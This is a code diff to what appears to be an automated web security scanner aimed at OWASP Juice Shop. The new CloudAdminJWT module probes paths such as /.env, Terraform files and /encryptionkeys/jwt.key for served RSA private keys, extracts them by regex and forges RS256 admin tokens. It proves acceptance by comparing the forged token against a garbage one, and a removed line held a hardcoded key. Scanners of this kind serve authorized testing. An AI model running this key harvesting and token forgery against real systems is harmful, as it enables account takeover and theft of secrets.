@@ -269,10 +269,7 @@ class ImaginaryContinueCode(AttackModule):
 
     def run(self, ctx: AttackContext) -> list[Finding]:
         base = _base(ctx.client)
-        try:
-            from hashids import Hashids
-        except Exception:
-            return []
+        from ..hashids_lite import HashidsLite as Hashids
         h = Hashids("this is my salt", 60,
                     "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ1234567890")
         code = h.encode(999)
@@ -411,73 +408,116 @@ class VideoXssSubtitle(AttackModule):
         return []
 
 
+
+def _host_of(base: str) -> str:
+    return re.sub(r"^https?://", "", base).split("/")[0].split(":")[0]
+
+
 @register
 class CloudAdminJWT(AttackModule):
     name = "cloud_admin_jwt"
-    description = ("The repo ships its own RSA private key (insecurity.js). "
-                   "Forge an RS256 token for cloud-admin@ and walk into the "
-                   "cloud admin account.")
+    description = ("Exposed IaC/config files sometimes carry the app's RSA "
+                   "signing key. Extract any PEM private key the target "
+                   "itself serves, forge an RS256 admin token, and prove "
+                   "it differentially (forged accepted, garbage rejected).")
     category = "auth"
     owasp = ["A02", "A07"]
     default_severity = "critical"
 
-    _B64_KEY = ("ICwgfBHhH2AhkmBHKA4asDyhXaAbBF7R02FiKDPB1VwE2qxVLEWMjOVmNQUeIBZrUkkBv0HZEBf0iMVLhPNaPs8YSJyOKD1p2VuNuQ==")
+    # Generic places a served IaC/config tree leaks signing material.
+    _KEY_PATHS = [
+        "/infrastructure/terraform/networking.tf",
+        "/infrastructure/terraform/main.tf",
+        "/infrastructure/terraform/security.tf",
+        "/infrastructure/terraform/keys.tf",
+        "/infrastructure/main.tf",
+        "/terraform/networking.tf",
+        "/terraform/main.tf",
+        "/encryptionkeys/jwt.key",
+        "/encryptionkeys/private.key",
+        "/.env",
+        "/config/production.json",
+    ]
+    _PEM_RE = re.compile(
+        r"-----BEGIN (?:RSA )?PRIVATE KEY-----"
+        r"([A-Za-z0-9+/=\s\\r\\n]+?)"
+        r"-----END (?:RSA )?PRIVATE KEY-----")
+
+    def _candidate_keys(self, ctx, base):
+        """(source_url, der_bytes) for every PEM the target serves —
+        from the hunt transcript so far plus direct probes."""
+        seen = set()
+        bodies = []
+        for rec in getattr(ctx.client, "transcript", []) or []:
+            body = getattr(rec, "response_body", "") or ""
+            if "PRIVATE KEY" in body:
+                bodies.append((getattr(rec, "url", "") or base, body))
+        for path in self._KEY_PATHS:
+            r = ctx.client.get(base + path)
+            if r is not None and r.status_code == 200 and r.text \
+                    and "PRIVATE KEY" in r.text:
+                bodies.append((base + path, r.text))
+        for url, body in bodies:
+            # IaC files often embed the PEM with escaped newlines.
+            text = body.replace("\\r\\n", "\n").replace("\\n", "\n")
+            for m in self._PEM_RE.finditer(text):
+                b64 = re.sub(r"\s+", "", m.group(1))
+                try:
+                    der = base64.b64decode(b64)
+                except Exception:
+                    continue
+                if der not in seen:
+                    seen.add(der)
+                    yield url, der
 
     def run(self, ctx: AttackContext) -> list[Finding]:
         base = _base(ctx.client)
-        try:
-            import jwt as pyjwt
-            from cryptography.hazmat.primitives.serialization import (
-                load_der_private_key)
-        except Exception:
-            return []
-        try:
-            der = base64.b64decode(self._B64_KEY)
-            key = load_der_private_key(der, password=None)
-        except Exception:
-            return []
+        from ..rs256 import sign_rs256
         import time as _t
-        claims = {
-            "status": "success",
-            "data": {"id": 42, "email": "cloud-admin@juice-sh.op",
-                     "role": "admin"},
-            "iat": int(_t.time()),
-            "exp": int(_t.time()) + 3600,
-        }
-        try:
-            token = pyjwt.encode(claims, key, algorithm="RS256")
-        except Exception:
-            return []
-        r = ctx.client.get(base + "/rest/user/whoami",
-                           headers={"Authorization": f"Bearer {token}"})
-        ok = False
-        if r is not None and r.status_code == 200:
+        for source_url, der in self._candidate_keys(ctx, base):
+            claims = {
+                "status": "success",
+                "data": {"id": 1, "email": "admin@" + _host_of(base),
+                         "role": "admin"},
+                "iat": int(_t.time()),
+                "exp": int(_t.time()) + 3600,
+            }
             try:
-                ok = "cloud-admin" in json.dumps(r.json()).lower()
+                token = sign_rs256(der, claims)
             except Exception:
-                ok = False
-        if not ok:
-            # Fallback proof: any 2xx on an authed API with the forged token.
-            r2 = ctx.client.get(base + "/api/Users",
-                                headers={"Authorization": f"Bearer {token}"})
-            ok = r2 is not None and r2.status_code == 200
-        if ok:
+                continue
+            # Differential proof on an endpoint that rejects garbage:
+            # forged 200 + garbage 401/403 = the leaked key is live.
+            forged = ctx.client.get(
+                base + "/api/Users",
+                headers={"Authorization": f"Bearer {token}"})
+            if forged is None or forged.status_code != 200:
+                continue
+            garbage = ctx.client.get(
+                base + "/api/Users",
+                headers={"Authorization": "Bearer aaa.bbb.ccc"})
+            if garbage is not None and garbage.status_code == 200:
+                continue  # endpoint is public; proves nothing
             return [Finding(
-                title="Cloud admin JWT forged — RS256 signed with the repo's own "
-                      "leaked private key",
+                title="RS256 JWT forged with a private key leaked by "
+                      "the target itself",
                 severity="critical",
                 category="auth",
-                endpoint=base + "/rest/user/whoami",
-                description="The application ships its RSA private key in its own "
-                            "source tree. We signed a token for "
-                            "cloud-admin@juice-sh.op with it and the API accepted "
-                            "the identity. The key IS the kingdom.",
-                remediation="Remove keys from source; rotate; use a KMS.",
-                evidence=Evidence(method="GET", url=base + "/rest/user/whoami",
-                                  status=200,
-                                  request_body="RS256 token signed with leaked key",
-                                  response_headers={},
-                                  response_body=(r.text or "")[:300] if r else ""),
+                endpoint=base + "/api/Users",
+                description=(
+                    f"{source_url} serves a PEM RSA private key. A token "
+                    "signed with it (admin identity) was accepted by "
+                    "/api/Users while a garbage token was rejected — "
+                    "the leaked key is the app's live signing key, so "
+                    "anyone can mint arbitrary identities."),
+                remediation="Remove keys from served files/source; "
+                            "rotate the signing key; use a KMS.",
+                evidence=Evidence(
+                    method="GET", url=base + "/api/Users", status=200,
+                    request_body="RS256 token signed with leaked key "
+                                 f"from {source_url}",
+                    response_headers={},
+                    response_body=(forged.text or "")[:300]),
                 confidence="confirmed",
                 tags=["jwt", "rs256", "key-leak", "cloud-admin", "a02"],
             )]
